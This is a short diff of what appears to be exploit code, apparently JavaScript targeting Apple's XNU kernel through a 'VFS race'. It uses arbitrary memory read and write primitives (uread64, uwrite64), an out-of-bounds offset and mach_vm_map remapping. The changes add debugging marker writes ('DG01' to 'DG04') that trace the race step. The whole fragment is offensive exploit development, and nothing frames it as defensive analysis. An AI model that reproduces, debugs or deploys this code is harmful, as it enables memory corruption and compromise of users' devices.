@@ -1439,15 +1439,19 @@
         }
         uwrite64(_marker_surface + 0x3F28n, 0x4d41503200000000n); // "MAP2"
         // 5. Read MO page — check if it has non-marker data
+        uwrite64(_marker_surface + 0x3F10n, 0x4447303100000000n); // "DG01" — before uread64
         let diag_first_val = uread64(pc_address + oob_offset);
+        uwrite64(_marker_surface + 0x3F10n, 0x4447303200000000n + diag_first_val); // "DG02"+val
         uwrite64(_marker_surface + 0x3F48n, diag_first_val);
+        uwrite64(_marker_surface + 0x3F10n, 0x4447303300000000n); // "DG03" — after write to 0x3F48
         if (diag_first_val != random_marker) {
-          uwrite64(_marker_surface + 0x3F10n, 0x5244324b00000000n); // "RD2K" — VFS race found data
+          uwrite64(_marker_surface + 0x3F10n, 0x5244324b00000000n); // "RD2K" — found data
           LOG("[+] VFS race found non-marker data! val=" + diag_first_val.hex());
         } else {
           uwrite64(_marker_surface + 0x3F10n, 0x4d524b3200000000n); // "MRK2"
           LOG("[i] VFS race: MO page still has random_marker");
         }
+        uwrite64(_marker_surface + 0x3F10n, 0x4447303400000000n); // "DG04" — after conditional
         // Restore pc_address to original PC mapping
         kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
         uwrite64(_marker_surface + 0x3F08n, 0x4445414c00000000n + (s << 40n)); // "DEAL<s>\0\0"
